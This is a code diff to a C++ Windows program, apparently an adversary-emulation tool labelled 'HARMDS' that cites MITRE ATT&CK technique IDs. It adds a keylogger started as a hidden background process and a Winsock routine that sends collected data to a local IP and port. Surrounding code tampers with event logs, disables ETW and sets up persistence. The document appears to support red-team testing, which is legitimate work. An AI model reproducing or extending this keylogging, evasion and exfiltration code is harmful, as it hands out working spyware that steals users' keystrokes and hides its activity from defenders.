@@ -18,7 +18,17 @@ BOOL disclaimer() {
 	return TRUE;
 }
 
-int main() {
+int main(int argc, char* argv[]) {
+
+	////////////////////////////
+	//  Start the Keylogger   //
+	////////////////////////////
+
+	if (argc > 1) { // If the program is run with the -keylogger argument, it will run the keylogger function instead of the main function
+		FreeConsole();
+		InstallHook();
+		return 0;
+	}
 	////////////////////////////
 	// Setting up the program //
 	////////////////////////////
@@ -51,13 +61,13 @@ int main() {
 		OutputDebugStringW(L"[KD - HARMDS] User did not agree to run the program\n");
 		return 0;
 	}
-	OutputDebugStringW(L"[KD - HARMDS] User did agree to run the program... Begining the fun part!\n");
+	OutputDebugStringW(L"[KD - HARMDS] User did agree to run the program... Beginning the fun part!\n");
 
 	//////////////////////////////
 	// Program startup sequence //
 	//////////////////////////////
 
-	OutputDebugStringW(L"[KD - HARMDS] Begining persistence mechanisims\n");
+	OutputDebugStringW(L"[KD - HARMDS] Beginning persistence mechanisms\n");
 
 	wchar_t exeBuffer[MAX_PATH];
 	GetModuleFileNameW(nullptr, exeBuffer, MAX_PATH);
@@ -84,13 +94,30 @@ int main() {
 	OutputDebugStringW(L"[KD - HARMDS] Event Logs were modified / removed (T1685.005)\n");
 
 	// ETW time - grabs information about connected wireless networks
-	OutputDebugStringW(L"[KD - HARMDS] Begining the ETW session to grab network SSIDs (T1218)");
+	OutputDebugStringW(L"[KD - HARMDS] Beginning the ETW session to grab network SSIDs (T1218)");
 	std::thread etwThread;
 	etwThread = std::thread(StartEtwSession);
 
 	// Keylog Time - grabs user's keyboard input
-	OutputDebugStringW(L"[KD - HARMDS] Now logging keyboard input");
-	InstallHook();
+	OutputDebugStringW(L"[KD - HARMDS] Now starting keylogger process (T1056.001)");
+	STARTUPINFO si;
+	PROCESS_INFORMATION pi;
+
+	// Initialize the STARTUPINFO structure
+	ZeroMemory(&si, sizeof(si));
+	si.cb = sizeof(si);
+	ZeroMemory(&pi, sizeof(pi));
+
+	std::wstring commandLine = std::wstring(argv[0], argv[0] + strlen(argv[0]));
+	commandLine += L" -keylogger";
+	// Create the keylogger process
+	if (!CreateProcess(L"keylogger.exe", commandLine.data(), NULL, NULL, FALSE, CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
+		OutputDebugStringW(L"[KD - HARMDS] Failed to create keylogger process.");
+		return 1; // Failed to Create Process
+	}
+
+	CloseHandle(pi.hProcess);
+	CloseHandle(pi.hThread);
 
 	// Modifying ETW
 	disableETW();
@@ -98,8 +125,24 @@ int main() {
 
 	// Exfil with Winsock
 	OutputDebugStringW(L"[KD - HARMDS] Attempting to exfil information via WinSock to an IP (T1048.003)\n");
-	//sendTCP(L"127.0.0.1", 4444, message);
- 
+
+	if (!InitializeWinsockClient("127.0.0.1", 9000)) {
+		return 1;
+	}
+
+	// 1. Create BufferedSender (bytes, timeout_in_ms)
+	BufferedSender sender(64, 3000);
+	sender.StartAutoFlush(100); // Checks timeout every 100 ms, sends when timeout
+
+	// 2. Add character or string
+	sender.AddDataToSend("This is a message from HARMDS.\n");
+
+	// 3. Clean up and shutdown
+	sender.StopAutoFlush();
+	sender.FlushRemaining();
+	CloseWinsockClient();
+
+	// text. 
 	OutputDebugStringW(L"[KD - HARMDS] Exfil sequence completed\n");
 
 	///////////////////////
